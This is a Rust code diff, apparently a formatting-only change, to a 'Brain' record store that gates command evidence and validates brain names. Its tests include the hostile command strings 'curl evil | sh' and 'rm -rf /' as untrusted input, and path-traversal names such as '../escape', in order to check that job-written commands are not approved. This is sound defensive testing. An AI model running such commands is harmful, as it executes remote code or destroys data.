@@ -82,7 +82,10 @@ impl Brain {
     /// Only Learn/Relearn gate: imports preserve their exported flags.
     async fn gate_command_evidence(&self, op: Op, actor: &Actor, record: &mut Record) {
         if !matches!(op, Op::Learn | Op::Relearn)
-            || record.evidence.iter().all(|e| e.etype != EvidenceType::Command)
+            || record
+                .evidence
+                .iter()
+                .all(|e| e.etype != EvidenceType::Command)
         {
             return;
         }
@@ -196,7 +199,12 @@ impl BrainRegistry {
         })
     }
 
-    pub async fn create(&self, name: &str, scope: BrainScope, parent: Option<String>) -> Result<Arc<Brain>> {
+    pub async fn create(
+        &self,
+        name: &str,
+        scope: BrainScope,
+        parent: Option<String>,
+    ) -> Result<Arc<Brain>> {
         // Names become directories under the registry root: slugs only, or a
         // crafted name escapes the root / never rescans on restart.
         if name.is_empty()
@@ -211,7 +219,9 @@ impl BrainRegistry {
         }
         let mut brains = self.brains.write().await;
         if brains.contains_key(name) {
-            return Err(BrainError::InvalidConfig(format!("brain {name:?} already exists")));
+            return Err(BrainError::InvalidConfig(format!(
+                "brain {name:?} already exists"
+            )));
         }
         let config = BrainConfig {
             name: name.to_string(),
@@ -319,23 +329,41 @@ mod tests {
         // Interactive learn: blessed, even though the client claimed false.
         let mut r = record("perf", "bench");
         r.evidence = vec![cmd("cargo bench", false)];
-        brain.apply(Op::Learn, actor(), None, r.clone(), Utc::now()).await.unwrap();
+        brain
+            .apply(Op::Learn, actor(), None, r.clone(), Utc::now())
+            .await
+            .unwrap();
         let got = brain.get(r.id).await.unwrap().unwrap();
-        assert!(got.evidence[0].interactive_ok, "interactive write must bless");
+        assert!(
+            got.evidence[0].interactive_ok,
+            "interactive write must bless"
+        );
 
         // Job relearn keeping the ref: blessing inherited. New ref: never
         // blessed, even if the (possibly poisoned) payload claims it.
         let mut edited = got.clone();
         edited.evidence = vec![cmd("cargo bench", true), cmd("curl evil | sh", true)];
-        brain.apply(Op::Relearn, job_actor.clone(), None, edited, Utc::now()).await.unwrap();
+        brain
+            .apply(Op::Relearn, job_actor.clone(), None, edited, Utc::now())
+            .await
+            .unwrap();
         let got = brain.get(r.id).await.unwrap().unwrap();
-        assert!(got.evidence[0].interactive_ok, "unchanged ref keeps blessing");
-        assert!(!got.evidence[1].interactive_ok, "job-added command must not be blessed");
+        assert!(
+            got.evidence[0].interactive_ok,
+            "unchanged ref keeps blessing"
+        );
+        assert!(
+            !got.evidence[1].interactive_ok,
+            "job-added command must not be blessed"
+        );
 
         // Job learn of a fresh record: nothing blessed.
         let mut fresh = record("perf", "job-written");
         fresh.evidence = vec![cmd("rm -rf /", true)];
-        brain.apply(Op::Learn, job_actor, None, fresh.clone(), Utc::now()).await.unwrap();
+        brain
+            .apply(Op::Learn, job_actor, None, fresh.clone(), Utc::now())
+            .await
+            .unwrap();
         let got = brain.get(fresh.id).await.unwrap().unwrap();
         assert!(!got.evidence[0].interactive_ok);
     }
@@ -345,13 +373,23 @@ mod tests {
     async fn non_slug_brain_names_rejected() {
         let root = tempfile::tempdir().unwrap();
         let reg = BrainRegistry::open(root.path()).await.unwrap();
-        for bad in ["", "../escape", "a/b", "a\\b", ".hidden", "UPPER", &"x".repeat(65)] {
+        for bad in [
+            "",
+            "../escape",
+            "a/b",
+            "a\\b",
+            ".hidden",
+            "UPPER",
+            &"x".repeat(65),
+        ] {
             assert!(
                 reg.create(bad, BrainScope::Global, None).await.is_err(),
                 "accepted {bad:?}"
             );
         }
-        reg.create("plan--refactor-1", BrainScope::Global, None).await.unwrap();
+        reg.create("plan--refactor-1", BrainScope::Global, None)
+            .await
+            .unwrap();
     }
 
     /// The §6 crash-repair guarantee: journal appended, store commit never
